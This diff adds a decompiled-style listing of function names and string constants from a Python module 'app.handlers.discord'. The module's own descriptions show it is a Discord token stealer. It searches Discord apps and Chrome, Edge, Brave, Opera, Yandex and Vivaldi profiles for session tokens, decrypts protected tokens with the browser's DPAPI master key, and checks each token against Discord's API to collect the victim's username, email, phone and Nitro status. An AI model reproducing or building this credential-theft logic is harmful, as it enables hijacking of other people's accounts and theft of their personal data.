@@ -1,0 +1,284 @@
+MODULE app.handlers.discord
+===========================
+
+Names, texts and values used by each function, in machine code order.
+This is not source code. Branches and loops are not shown. Most logging calls are hidden.
+
+
+----------------------------------------------------------------------
+FUNCTION __init__   (address 0x7b060, 775 bytes)
+
+  'name'
+  'db_path'
+  'type'
+
+----------------------------------------------------------------------
+FUNCTION _get_discord_clients   (address 0x7b370, 5141 bytes)
+Developer description: Get list of Discord clients to check (same as Java).
+
+  'environ'
+  'get'
+  ('APPDATA', '')
+  'environ'
+  'get'
+  ('LOCALAPPDATA', '')
+  'DiscordClient'
+  'Discord'
+  'join'
+  'discord'
+  'DiscordClientType'
+  'ENCRYPTED'
+  'DiscordClient'
+  'Discord PTB'
+  'join'
+  'discordptb'
+  'DiscordClientType'
+  'ENCRYPTED'
+  'DiscordClient'
+  'Discord Canary'
+  'join'
+  'discordcanary'
+  'ENCRYPTED'
+  'DiscordClient'
+  'Lightcord'
+  'join'
+  'Lightcord'
+  'UNENCRYPTED'
+  'DiscordClient'
+  'Opera'
+  'join'
+  'Opera Stable'
+  'Opera Software'
+  'BROWSER'
+  'DiscordClient'
+  'Opera GX'
+  'join'
+  'Opera GX Stable'
+  'Opera Software'
+  'BROWSER'
+  'DiscordClient'
+  'Chrome SxS'
+  'join'
+  'Chrome SxS'
+  'User Data'
+  'Google'
+  'UNENCRYPTED'
+  'DiscordClient'
+  'Google Chrome'
+  'join'
+  'Chrome'
+  'User Data'
+  'Google'
+  'BROWSER'
+  'DiscordClient'
+  'Microsoft Edge'
+  'join'
+  'Edge'
+  'User Data'
+  'Microsoft'
+  'BROWSER'
+  'DiscordClient'
+  'Brave'
+  'join'
+  'Brave-Browser'
+  'User Data'
+  'BraveSoftware'
+  'BROWSER'
+  'DiscordClient'
+  'Yandex'
+  'join'
+  'YandexBrowser'
+  'User Data'
+  'Yandex'
+  'BROWSER'
+  'DiscordClient'
+  'Vivaldi'
+  'join'
+  'User Data'
+  'Vivaldi'
+  'BROWSER'
+
+----------------------------------------------------------------------
+FUNCTION _regex_file   (address 0x7c790, 4072 bytes)
+Developer description: Read file and extract all regex matches.
+
+  'ignore'
+  'r'
+  'read'
+  'finditer'
+  'content'
+  'group'
+
+----------------------------------------------------------------------
+FUNCTION _get_unencrypted_tokens   (address 0x7d780, 3223 bytes)
+Developer description: Get unencrypted tokens from leveldb directory.
+
+  'join'
+  'TOKEN_REGEX'
+  '_regex_file'
+  'tokens'
+  'path'
+  'tokens'
+
+----------------------------------------------------------------------
+FUNCTION _get_encrypted_tokens   (address 0x7e420, 10306 bytes)
+Developer description: Get encrypted tokens from leveldb directory and decrypt them.
+
+  'Getting encrypted tokens'
+  'Path: '
+  'Path does not exist'
+  'join'
+  'Local State'
+  'Local State missing'
+  'Directory exists but Local State file missing'
+  'Local State found'
+  'get_browser_dpapi_master_key'
+  'No master key'
+  'Could not retrieve master key'
+  'Master key retrieved'
+  'Key length: '
+  'join'
+  'ENCRYPTED_TOKEN_REGEX'
+  'base64'
+  'b64decode'
+  'replace'
+  ('dQw4w9WgXcQ:', '')
+  'gcm_decrypt'
+  'tokens'
+  'decode'
+  ('utf-8')
+  'Token decrypt failed'
+  'Could not decrypt an encrypted token'
+  'ENCRYPTED_TOKEN_REGEX'
+  '_regex_file'
+  'path'
+  'tokens'
+  'Get encrypted tokens failed'
+
+----------------------------------------------------------------------
+FUNCTION _get_token_info   (address 0x80c70, 4855 bytes)
+Developer description: Validate token and get user info from Discord API.
+
+  'Authorization'
+  'application/json'
+  'Content-Type'
+  'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36'
+  'User-Agent'
+  'requests'
+  'get'
+  10
+  ('https://discord.com/api/v9/users/@me')
+  ('headers', 'timeout')
+  'ok'
+  'json'
+  'get'
+  ('username', '')
+  'get'
+  ('discriminator', '0')
+  'get'
+  ('email')
+  'Not linked'
+  'get'
+  ('phone')
+  'Not linked'
+  'get'
+  ('premium_type', 0)
+  '0'
+  'get'
+  'global_name'
+  '#'
+  'token'
+  'get'
+  'id'
+  ('id', '')
+  'username'
+  'Get token info failed'
+  'displayName'
+  'email'
+  'phone'
+  'hasNitro'
+
+----------------------------------------------------------------------
+FUNCTION get_discord_tokens   (address 0x81f70, 6037 bytes)
+Developer description: Collect all Discord tokens from all clients. Returns list of token info dicts.
+
+  'get_discord_tokens.<locals>.inner'
+  'inner'
+  'Starting token collection'
+  'Beginning Discord token collection'
+  'ThreadPoolExecutor'
+  (1)
+  ('max_workers')
+  'submit'
+  'result'
+  '_TIMEOUT'
+  ('timeout')
+  'FuturesTimeoutError'
+  'd.to'
+  '_TIMEOUT'
+  's'
+  'Token collection timeout'
+  'Exceeded '
+  '_TIMEOUT'
+  's timeout'
+  'd.ex'
+  slice(None, 20, None)
+  'Token collection failed'
+
+----------------------------------------------------------------------
+FUNCTION inner   (address 0x83710, 12107 bytes)
+
+  ('d0', 'scan')
+  '_get_discord_clients'
+  'Checking client'
+  'Checking for tokens in '
+  'name'
+  'type'
+  'DiscordClientType'
+  'ENCRYPTED'
+  'join'
+  'db_path'
+  'leveldb'
+  'Local Storage'
+  '_get_encrypted_tokens'
+  'type'
+  'DiscordClientType'
+  'UNENCRYPTED'
+  'join'
+  'db_path'
+  'leveldb'
+  'Local Storage'
+  '_get_unencrypted_tokens'
+  'type'
+  'DiscordClientType'
+  'BROWSER'
+  'get_browser_profiles'
+  'db_path'
+  'join'
+  'db_path'
+  'leveldb'
+  'Local Storage'
+  'tokens_to_add'
+  '_get_unencrypted_tokens'
+  'tokens_to_add'
+  'Tokens found'
+  'Found '
+  ' token(s) for '
+  'name'
+  'tokens'
+  'Failed to get tokens for '
+  'name'
+  'tokens'
+  'Duplicates removed'
+  'Removed '
+  ' duplicate tokens'
+  'token_info_list'
+  '_get_token_info'
+  'Invalid tokens removed'
+  'Removed '
+  ' invalid/expired tokens'
+  'd9'
+  'v'
+  'Collection complete'
+  'Collected '
+  ' valid tokens with user info'
